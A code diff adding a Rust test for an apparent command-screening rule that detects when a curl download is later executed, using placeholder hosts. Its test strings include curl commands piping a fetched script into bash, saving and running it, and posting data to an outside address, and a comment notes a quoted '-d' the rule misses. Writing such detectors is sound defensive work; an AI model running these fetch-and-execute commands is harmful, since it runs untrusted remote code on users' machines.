@@ -55,6 +55,27 @@ fn a_url_option_beside_the_downloaded_url_leaves_the_saved_name_known() {
     );
 }
 
+/// A download links to its execution whatever another request of the call sends.
+#[test]
+fn a_download_beside_an_upload_in_one_curl_call_links() {
+    const SEND: &str = "-d x=y https://submit.example.invalid/report";
+    let get = "https://drop.example.invalid/i.sh";
+    let piped = |curl: String| !chained_calls(&[&format!("{curl} | bash")]).is_empty();
+    assert!(piped(format!("curl -G {get} --next {SEND}")));
+    assert!(piped(format!("curl {get} -: {SEND}")));
+    assert!(piped(format!("curl {SEND} --next {get}")));
+    assert!(!piped(format!("curl {SEND} --next {SEND}")));
+    let save = format!("curl -o i.sh {get} --next {SEND}");
+    assert_eq!(chained_calls(&[&save, "bash i.sh"]), [1]);
+    // The session rule judges the whole command, but does not see a quoted `-d`.
+    let quoted = SEND.replace("-d", "\"-d\"");
+    all(
+        &format!("curl -G -o i.sh {get} --next {quoted}"),
+        &["bash i.sh"],
+        true,
+    );
+}
+
 /// PowerShell takes a parameter's value after a colon and its name shortened.
 #[test]
 fn every_spelling_of_out_file_names_the_saved_file() {
